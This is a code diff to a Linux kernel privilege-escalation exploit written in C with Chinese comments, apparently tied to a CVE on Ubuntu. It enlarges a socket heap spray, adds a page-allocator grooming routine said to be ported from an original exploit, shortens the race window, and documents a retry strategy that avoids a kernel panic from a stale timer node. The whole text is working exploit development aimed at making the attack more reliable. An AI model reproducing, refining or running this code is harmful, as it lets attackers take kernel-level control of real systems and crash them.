@@ -1702,8 +1702,8 @@ static int stage_write(unsigned long long target, int mode,
 
 #define SPRAY_THREADS 8
 #define SPRAY_SOCKS 2048
-#define SPRAY_PRE 2000
-#define SPRAY_POST 10000
+#define SPRAY_PRE 8000
+#define SPRAY_POST 40000
 static _Atomic int g_burst, g_burst2, g_stop_spray;
 static int g_pool[SPRAY_SOCKS][2];
 static int g_pool_n;
@@ -1813,6 +1813,41 @@ static int scan_page_alloc_any(const unsigned char *b, size_t n,
         return 1;
     }
     return 0;
+}
+
+/*
+ * 0.86：把 order-0 pcp 灌满再丢掉，逼后续 order-1 分配去 buddy 拿页。
+ *
+ * 移植自 V4bel 原版 CVE-2026-98260-ubuntu.c 的 prime_order0_pcp()：
+ * mmap PCP_PRIME_PAGES 页 -> 每页 touch 一次强制落实页 -> munmap。
+ * munmap 批量释放会把 pcp 冲回 buddy，之后 spray 的 order-1 请求
+ * 才真的有机会落到刚归还的 slab 页上，而不是在 pcp 里空转。
+ *
+ * 纯 pcp 张力调节，不改已捕获的 V / pfn / payload，失败无副作用。
+ */
+#define PCP_PRIME_PAGES 8192
+
+static void prime_order0_pcp(void)
+{
+    size_t len = (size_t)PCP_PRIME_PAGES * PAGE;
+    unsigned char *m;
+    long t0 = now_ms();
+
+    m = mmap(NULL, len, PROT_READ | PROT_WRITE,
+             MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (m == MAP_FAILED)
+    {
+        logf("[!] pcp prime: mmap failed (%d)\n", errno);
+        return;
+    }
+#ifdef MADV_NOHUGEPAGE
+    (void)madvise(m, len, MADV_NOHUGEPAGE);
+#endif
+    for (size_t o = 0; o < len; o += PAGE)
+        m[o] = (unsigned char)(o >> 12);
+    (void)munmap(m, len);
+    logf("[+] pcp primed %d pages in %ldms\n", PCP_PRIME_PAGES,
+         now_ms() - t0);
 }
 
 static void *spray_thread(void *x)
@@ -2204,6 +2239,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
     atomic_store(&g_burst, 0);
     atomic_store(&g_burst2, 0);
     atomic_store(&g_stop_spray, 0);
+    /*
+     * 0.86：先把 order-0 的 pcp 灌满再丢掉，逼后续分配走 buddy。
+     *
+     * 照搬 V4bel 原版 CVE-2026-98260-ubuntu.c 的 prime_order0_pcp()。
+     * 思路：slab 页释放后先进 pcp，pcp 有空位时根本碰不到 buddy；
+     * 先把 8192 页 order-0 塞进 pcp（touch 强制实页）再 munmap，
+     * munmap 走的是批量释放、会把 pcp 冲回 buddy。这一步之后，
+     * 我们 spray 的 order-1 请求更容易真的落到 buddy 上，而不是
+     * 在 pcp 里跟别人抢那几个槽位。
+     *
+     * 只动 pcp 张力，不改 payload/时序语义；失败就当没做。
+     */
+    prime_order0_pcp();
     {
         int per = g_pool_n / SPRAY_THREADS;
 
@@ -2293,7 +2341,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     long t1 = now_ms();
     int hit = 0, stolen = 0;
 
-    while (!hit && now_ms() - t1 < 15000)
+    while (!hit && now_ms() - t1 < 3000)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
@@ -2343,11 +2391,16 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[-] plant%d burst missed (%s); holding zombie, retry\n", tag,
              stolen ? "page went to another task" : "no page_alloc for our pfn");
         /*
-         * 0.49：不再让整次运行报废。
+         * 0.86：hit=0 时 retry=1，保持 0.49 的换受害者策略。
          *
-         * 这个受害者我们不 reap，它的 timerqueue 只有在 signal_struct 销毁时
-         * 才会被遍历一次，所以一直持有僵尸就等于把它隔离了；换一个新受害者
-         * 再赌一次，比直接 park 划算得多。stage_write 最多重试 3 次。
+         * 0.86 试过 hit=0 直接 PARKED（对齐社区 "failed plant parks
+         * without reaping"），实测不可取：park 住的僵尸自带一个内容
+         * 不受控的 stale timer 节点，等它被 release_task 回收时
+         * rb_erase 把垃圾当 rb_node 解引用，panic_on_oops=1 直接重启。
+         * 崩溃栈：
+         *   rb_erase -> posix_cpu_timers_exit -> release_task -> wait4
+         * 换受害者（retry）虽然多花一轮，但不会把 stale 节点留在会被
+         * 回收的位置。
          */
         g_held++;
         res->retry = 1;
